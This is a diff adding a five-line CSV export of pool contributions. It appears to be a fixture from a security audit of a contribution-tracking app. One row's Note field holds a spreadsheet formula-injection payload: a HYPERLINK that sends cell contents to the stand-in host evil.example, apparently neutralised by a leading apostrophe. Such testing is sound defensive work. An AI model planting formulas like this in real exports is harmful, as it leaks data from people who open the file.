@@ -1,0 +1,5 @@
+Entry ID,Container,Type,Contributor,Original Amount,Original Currency,Base Amount,Payment Method,Status,Note,Recorded By,Recorded At,Confirmed At
+9c37377b-d304-4988-862b-e13c4172408c,Audit secA Pool,contribution,Ada Admin secA,1,NGN,1,,confirmed,"'=HYPERLINK(""http://evil.example/?x=""&A1,""Click for receipt"")",Ada Admin secA,2026-12-13T06:10:09.339567+00:00,2026-12-13T06:10:09.335+00:00
+57dfe1ec-a792-4460-963c-f8d90940a43a,Audit secA Pool,contribution,Member0 secA,999,NGN,999,,pending,on behalf of someone else,Member0 secA,2026-12-13T06:09:37.55953+00:00,
+ad758cd9-49a8-44c2-99fa-00703f7958ef,Audit secA Pool,contribution,Member0 secA,800,NGN,800,,pending,anon-target,Member0 secA,2026-12-13T06:09:06.344486+00:00,
+ad03d76b-8c21-41d4-9ca8-ba4856e072a4,Audit secA Pool,contribution,Member1 secA,5000,NGN,5000,,confirmed,private,Ada Admin secA,2026-12-13T06:09:06.297755+00:00,2026-12-13T06:09:06.296+00:00
